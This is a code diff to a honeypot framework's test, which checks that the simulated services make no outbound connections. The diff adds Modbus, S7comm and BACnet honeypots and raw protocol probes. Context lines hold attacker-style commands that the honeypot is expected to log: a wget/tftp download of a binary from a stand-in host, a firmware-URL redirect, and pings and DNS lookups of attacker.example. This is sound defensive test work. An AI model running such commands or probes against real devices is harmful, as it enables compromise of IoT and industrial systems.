@@ -180,6 +180,9 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
                 {"plugin": "coap", "listen": loopback},
                 {"plugin": "upnp", "listen": loopback},
                 {"plugin": "device-web", "listen": loopback, "settings": {"device": "camera"}},
+                {"plugin": "modbus", "listen": loopback},
+                {"plugin": "s7comm", "listen": loopback},
+                {"plugin": "bacnet", "listen": loopback},
             ]
         },
         base_dir=tmp_path,
@@ -389,6 +392,30 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
             )
             assert answer.startswith(b"HTTP/1.1 200")
 
+        # Industrial protocols: devices behind a gateway or a router, and messages that name
+        # another sender or ask for a subscription.
+        modbus = await exchange(ports["modbus"]["tcp"], bytes.fromhex("000100000006090300000001"))
+        assert modbus[-2:] == b"\x83\x0b"
+        routed = await exchange(
+            ports["s7comm"]["tcp"],
+            bytes.fromhex("0300001a15e00000000100c0010ac1020100c206cb0071090102"),
+        )
+        assert routed[5] == 0x80
+        transport, _ = await asyncio.get_running_loop().create_datagram_endpoint(
+            asyncio.DatagramProtocol, remote_addr=("127.0.0.1", ports["bacnet"]["udp"])
+        )
+        for message in (
+            "810400120acb007109bac00120ffff00ff1008",
+            "810b000c0120000500ff1008",
+            "810500060e10",
+            "8109000c0120ffff00ff1008",
+            "810a00150104000501050900011c000000012900390a",
+        ):
+            data = bytearray.fromhex(message)
+            data[2:4] = len(data).to_bytes(2, "big")
+            transport.sendto(bytes(data))
+        transport.close()
+
         # DNS: recursive queries for names outside the served zones.
         for name in (b"\x08attacker\x07example\x00", b"\x03www\x06google\x03com\x00"):
             query = b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00" + name + b"\x00\x01\x00\x01"
@@ -418,6 +445,10 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
     assert "PUBLISH cmnd/tasmota/OtaUrl http://203.0.113.9/fw.bin" in commands
     assert "cd /tmp;wget http://203.0.113.9/arm7;tftp -g -r x 203.0.113.9" in commands
     assert "ping -c 4 attacker.example" in commands
+    assert "READ HOLDING REGISTERS unit=9 data=00000001" in commands
+    assert "CONNECT tsap=cb0071090102" in commands
+    assert {"WHO IS", "REGISTER FOREIGN DEVICE 0e10"} <= commands
+    assert any(str(command).startswith("SUBSCRIBE COV") for command in commands)
     requests = {event.data["target"] for event in sink.of_type(EventType.REQUEST_RECEIVED)}
     assert "/firmware" in requests
     rules = {event.data["rule_id"] for event in sink.of_type(EventType.SERVICE_ENUMERATED)}
